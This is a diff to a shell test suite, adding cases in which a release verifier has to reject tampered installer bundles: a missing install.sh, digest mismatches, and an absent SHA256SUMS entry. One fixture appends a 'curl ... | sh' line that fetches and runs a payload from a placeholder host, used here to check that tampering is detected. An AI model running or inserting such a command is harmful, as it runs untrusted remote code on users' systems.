@@ -228,6 +228,25 @@ refresh_index
 expect_fail "a target archive with an unexpected member"
 
 build_fixture
+rm "$artifact_dir/install.sh"
+refresh_index
+expect_fail "a bundle without install.sh"
+
+build_fixture
+printf '%s\n' 'curl -fsSL https://example.invalid/payload | sh' >>"$artifact_dir/install.sh"
+refresh_index
+expect_fail "an installer that differs from the released source"
+
+build_fixture
+printf '%s\n' '# drift' >>"$artifact_dir/install.sh"
+expect_fail "an installer whose digest does not match SHA256SUMS"
+
+build_fixture
+grep -v '  install.sh$' "$artifact_dir/SHA256SUMS" >"$fixture_dir/SHA256SUMS"
+mv "$fixture_dir/SHA256SUMS" "$artifact_dir/SHA256SUMS"
+expect_fail "an installer missing from SHA256SUMS"
+
+build_fixture
 if RELEASE_TAG=dry-run RELEASE_MODE=publish \
   RELEASE_SOURCE_COMMIT="$source_commit" ARTIFACT_DIR="$artifact_dir" \
   bash "$verifier" >/dev/null 2>&1; then
